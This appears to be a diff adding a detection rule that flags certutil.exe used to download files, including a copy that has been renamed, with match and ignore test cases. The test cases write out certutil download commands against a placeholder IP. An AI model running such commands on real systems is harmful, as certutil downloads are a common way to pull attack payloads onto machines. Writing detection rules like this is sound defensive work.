@@ -1,0 +1,21 @@
+id: certutil-download
+title: Certutil used to download a file
+level: high
+tags: [attack.command-and-control, attack.t1105]
+logsource: {category: process_creation, product: windows}
+detection:
+  # OriginalFileName still matches when the program has been renamed.
+  tool:
+    - Image|endswith: '\certutil.exe'
+    - OriginalFileName: 'CertUtil.exe'
+  option:
+    CommandLine|contains|windash: ['-urlcache', '-verifyctl', '-url ']
+  remote:
+    CommandLine|contains: '://'
+  condition: all of them
+tests:
+  match:
+    - {Image: 'C:\Windows\System32\certutil.exe', CommandLine: 'certutil -urlcache -f http://203.0.113.5/a.txt a.txt'}
+    - {Image: 'C:\Temp\c.exe', OriginalFileName: 'CertUtil.exe', CommandLine: 'c /urlcache /f http://203.0.113.5/a.txt a.txt'}
+  ignore:
+    - {Image: 'C:\Windows\System32\certutil.exe', CommandLine: 'certutil -hashfile setup.exe SHA256'}
